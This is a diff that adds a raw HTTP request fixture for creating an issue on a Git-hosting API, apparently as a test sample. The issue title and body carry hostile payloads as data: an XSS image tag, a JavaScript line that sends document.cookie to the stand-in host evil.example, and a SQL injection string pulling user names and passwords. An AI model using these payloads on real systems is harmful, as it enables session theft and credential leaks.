@@ -1,0 +1,9 @@
+# Creating an issue through the API, as tea or a bot would.
+POST /api/v1/repos/alice/demo/issues HTTP/1.1
+Host: git.example.com
+User-Agent: tea/0.9.2
+Accept: application/json
+Content-Type: application/json
+Authorization: token 0123456789abcdef0123456789abcdef01234567
+
+{"title":"XSS: <img src=x onerror=alert(1)> in the README renderer","body":"Steps:\n\n```js\nfetch('/api/v1/user').then(r => r.json()).then(u => { new Image().src = 'https://evil.example/?' + document.cookie })\n```\n\nand `' UNION SELECT name, passwd FROM user --`","labels":[3],"assignees":["bob"]}
